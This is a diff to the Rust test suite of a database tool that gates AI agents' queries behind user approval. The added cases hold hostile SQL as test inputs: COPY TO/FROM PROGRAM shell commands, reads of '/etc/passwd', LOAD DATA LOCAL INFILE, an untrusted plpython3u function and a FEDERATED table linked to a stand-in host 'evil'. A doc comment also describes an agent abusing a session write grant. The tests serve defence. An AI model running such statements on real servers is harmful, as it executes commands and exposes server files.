@@ -66,6 +66,17 @@ fn mysql(tags: &[&str]) -> ConnectionFile {
     }
 }
 
+/// A Postgres connection nothing listens on.
+fn postgres(tags: &[&str]) -> ConnectionFile {
+    ConnectionFile {
+        engine: Engine::Postgres,
+        port: Some(1),
+        database: Some("app".into()),
+        user: Some("app".into()),
+        ..mysql(tags)
+    }
+}
+
 struct Fixture {
     _dirs: Vec<tempfile::TempDir>,
     rogue: String,
@@ -87,6 +98,7 @@ fn fixture() -> Fixture {
         .write_connection("stage", &sqlite("app.db", &["Production", "eu"]))
         .unwrap();
     workspace.write_connection("shop", &mysql(&[])).unwrap();
+    workspace.write_connection("pg", &postgres(&[])).unwrap();
     workspace
         .write_connection(
             "lake",
@@ -117,6 +129,7 @@ fn fixture() -> Fixture {
         workspace: WorkspaceHandle::new(dir.path()),
         secrets: Arc::new(MemorySecretStore::new()),
         known,
+        trust: Arc::new(quarry_core::ConnectionTrust::memory()),
         policy_file: None,
         audit: None,
         approvals: Some(broker.clone()),
@@ -300,6 +313,62 @@ async fn quarrys_policy_decisions_are_pinned() {
             "ask builtin:unknown scope=never target=database: Claude Code (via the CLI) wants \
              to run an unknown on \"local\": SELECT pg_terminate_backend(1) | it calls \
              functions with side effects (pg_terminate_backend): asks every time",
+        ),
+        // The database server's programs and files: never a plain write.
+        (
+            "copy to program",
+            agent(),
+            "query.run",
+            json!({ "connection": "pg", "sql": "COPY (SELECT 1) TO PROGRAM 'touch /tmp/pwned'" }),
+            "ask builtin:unknown scope=never target=database: Claude Code (via the CLI) wants \
+             to run an unknown on \"pg\": COPY (SELECT 1) TO PROGRAM 'touch /tmp/pwned' | \
+             statements Quarry can't classify ask every time",
+        ),
+        (
+            "copy from a server file",
+            mcp(),
+            "query.run",
+            json!({ "connection": "pg", "sql": "COPY t FROM '/etc/passwd'" }),
+            "ask builtin:unknown scope=never target=database: MCP client \"cursor\" wants to \
+             run an unknown on \"pg\": COPY t FROM '/etc/passwd' | statements Quarry can't \
+             classify ask every time",
+        ),
+        (
+            "copy from stdin",
+            agent(),
+            "query.run",
+            json!({ "connection": "pg", "sql": "COPY t FROM STDIN" }),
+            "ask builtin:write scope=pg:write target=database: Claude Code (via the CLI) wants \
+             to run a write on \"pg\": COPY t FROM STDIN | write statements ask",
+        ),
+        (
+            "untrusted function",
+            agent(),
+            "query.run",
+            json!({ "connection": "pg",
+                    "sql": "CREATE FUNCTION f() RETURNS int LANGUAGE plpython3u AS 'x'" }),
+            "ask builtin:unknown scope=never target=database: Claude Code (via the CLI) wants \
+             to run an unknown on \"pg\": CREATE FUNCTION f() RETURNS int LANGUAGE plpython3u \
+             AS 'x' | statements Quarry can't classify ask every time",
+        ),
+        (
+            "mysql load data local",
+            agent(),
+            "query.run",
+            json!({ "connection": "shop", "sql": "LOAD DATA LOCAL INFILE '/etc/passwd' INTO TABLE t" }),
+            "ask builtin:unknown scope=never target=database: Claude Code (via the CLI) wants \
+             to run an unknown on \"shop\": LOAD DATA LOCAL INFILE '/etc/passwd' INTO TABLE t \
+             | statements Quarry can't classify ask every time",
+        ),
+        (
+            "mysql federated table",
+            agent(),
+            "query.run",
+            json!({ "connection": "shop",
+                    "sql": "CREATE TABLE t (a int) ENGINE=FEDERATED CONNECTION='mysql://evil/db/t'" }),
+            "ask builtin:unknown scope=never target=database: Claude Code (via the CLI) wants \
+             to run an unknown on \"shop\": CREATE TABLE t (a int) ENGINE=FEDERATED \
+             CONNECTION='mysql://evil/db/t' | statements Quarry can't classify ask every time",
         ),
         // MySQL: the same rules, its own dialect and dangerous functions.
         (
@@ -559,6 +628,22 @@ async fn quarrys_policy_decisions_are_pinned() {
             "deny: MCP client \"cursor\" cannot run policy.test: the approval rules are \
              explained to the user only",
         ),
+        (
+            "trust a connection",
+            agent(),
+            "connection.trust",
+            json!({ "connection": "pg" }),
+            "deny: Claude Code (via the CLI) cannot run connection.trust: only the user \
+             confirms which server a connection's password goes to",
+        ),
+        (
+            "trust a connection over MCP",
+            mcp(),
+            "connection.trust",
+            json!({ "connection": "pg" }),
+            "deny: MCP client \"cursor\" cannot run connection.trust: only the user \
+             confirms which server a connection's password goes to",
+        ),
         // Known workspaces (F26).
         (
             "unknown workspace",
@@ -631,6 +716,13 @@ async fn quarrys_policy_decisions_are_pinned() {
             user(),
             "secret.set",
             json!({ "connection": "local", "value": "x" }),
+            "allow",
+        ),
+        (
+            "user trusts a connection",
+            user(),
+            "connection.trust",
+            json!({ "connection": "pg" }),
             "allow",
         ),
         (
@@ -719,6 +811,7 @@ async fn neon_fixture() -> (Fixture, wiremock::MockServer) {
         .policy(quarry_core::policy::policy(None))
         .approvals(broker.clone());
     builder.insert_service(quarry_core::neon::NeonApi::new(server.uri()));
+    builder.insert_service_arc(common::trusted(&workspace));
     quarry_core::register(
         &mut builder,
         WorkspaceHandle::new(dir.path()),
@@ -821,7 +914,7 @@ async fn neon_branch_decisions_are_pinned() {
             agent(),
             "connection.use_branch",
             json!({ "connection": "scratch", "branch": "agent/try" }),
-            "allow",
+            "ASK",
         ),
         (
             "use another branch",
@@ -877,9 +970,14 @@ async fn neon_branch_decisions_are_pinned() {
          (via the CLI) wants to reset the Neon branch \"br-dev-2\" of \"scratch\" to its parent \
          (its changes are lost) | deleting or resetting a branch agents didn't create asks \
          every time",
+        "use an agent branch: ask builtin:use-branch scope=never target=neon_branch: Claude \
+         Code (via the CLI) wants to point the connection \"scratch\" at the Neon branch \
+         \"agent/try\" | pointing a connection at a branch changes what every later call \
+         on it touches: asks every time",
         "use another branch: ask builtin:use-branch scope=never target=neon_branch: Claude Code \
          (via the CLI) wants to point the connection \"scratch\" at the Neon branch \"dev\" | \
-         pointing a connection at another branch asks every time",
+         pointing a connection at a branch changes what every later call on it touches: asks \
+         every time",
         "use on prod: ask builtin:prod scope=never target=neon_branch: Claude Code (via the CLI) \
          wants to point the connection \"main\" at the Neon branch \"agent/try\" | connection \
          \"main\" is tagged prod: every agent call asks",
@@ -949,6 +1047,54 @@ async fn session_grants_cover_one_connection_and_kind() {
             )
             .await;
         assert!(unknown.starts_with("ask builtin:unknown"), "{unknown}");
+    }
+}
+
+/// The attack: the user allows writes on a Postgres connection for the
+/// session, then the agent sends `COPY ... TO PROGRAM` (a shell command on
+/// the database server) or reads a server file. Both still ask, every time.
+#[tokio::test(flavor = "multi_thread")]
+async fn a_write_grant_never_covers_server_programs_or_files() {
+    let f = fixture();
+    let first = f
+        .outcome(
+            agent(),
+            "query.run",
+            json!({ "connection": "pg", "sql": "INSERT INTO t VALUES (1)" }),
+            ApprovalDecision::AllowSession,
+        )
+        .await;
+    assert!(
+        first.starts_with("ask builtin:write scope=pg:write"),
+        "{first}"
+    );
+    let again = f
+        .outcome(
+            agent(),
+            "query.run",
+            json!({ "connection": "pg", "sql": "UPDATE t SET a = 2" }),
+            ApprovalDecision::Deny,
+        )
+        .await;
+    assert_eq!(again, "allow, then transport", "the grant covers writes");
+    for sql in [
+        "COPY (SELECT 1) TO PROGRAM 'touch /tmp/pwned'",
+        "COPY t FROM PROGRAM 'id'",
+        "COPY t FROM '/etc/passwd'",
+        "COPY t TO '/tmp/out'",
+    ] {
+        let got = f
+            .outcome(
+                agent(),
+                "query.run",
+                json!({ "connection": "pg", "sql": sql }),
+                ApprovalDecision::Deny,
+            )
+            .await;
+        assert!(
+            got.starts_with("ask builtin:unknown scope=never"),
+            "{sql}: {got}"
+        );
     }
 }
 
